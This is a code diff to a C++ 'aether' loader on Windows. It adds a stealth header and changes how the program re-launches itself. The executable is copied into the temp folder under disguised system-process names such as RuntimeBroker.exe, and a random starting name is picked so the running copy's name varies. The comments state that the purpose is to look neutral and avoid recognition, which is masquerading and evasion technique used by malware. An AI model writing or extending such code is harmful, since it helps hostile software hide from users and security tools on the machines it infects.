@@ -3,6 +3,7 @@
 #include <cwchar>
 
 #include "log.hpp"
+#include "stealth.hpp"
 
 namespace aether {
 namespace {
@@ -101,15 +102,23 @@ bool reexec_neutral(std::string& report) {
     }
     const std::wstring folder(temp, temp_length);
 
-    // Copy the executable to a neutral-looking name in the temp folder. A
-    // stale copy left by an earlier run (a name that already exists) is
-    // deleted and copied over: a copy that is still running refuses the
-    // delete and is skipped, so the leftover does not push the loader back to
-    // its own name. A failed delete or copy is logged and the next name is
-    // tried.
+    // Copy the executable to a neutral-looking name in the temp folder: the
+    // names are tried from a random start position (wrapping around), so the
+    // file a copy runs under is not always RuntimeBroker.exe. A stale copy left
+    // by an earlier run (a name that already exists) is deleted and copied
+    // over: a copy that is still running refuses the delete and is skipped, so
+    // the leftover does not push the loader back to its own name. A failed
+    // delete or copy is logged and the next name is tried.
+    constexpr std::size_t kNameCount = sizeof(kNeutralNames) / sizeof(kNeutralNames[0]);
+    const std::size_t start = static_cast<std::size_t>(
+        stealth::random_between(0u, static_cast<std::uint32_t>(kNameCount)));
+    LOG_INFO("reexec: starting the neutral copy names at \"%s\" (name %zu of %zu, picked at "
+             "random)",
+             wide_to_utf8(kNeutralNames[start]).c_str(), start + 1, kNameCount);
     std::wstring destination;
     bool replaced = false;
-    for (const wchar_t* name : kNeutralNames) {
+    for (std::size_t step = 0; step < kNameCount; ++step) {
+        const wchar_t* name = kNeutralNames[(start + step) % kNameCount];
         const std::wstring candidate = folder + name;
         if (CopyFileW(source.c_str(), candidate.c_str(), TRUE)) {
             destination = candidate;
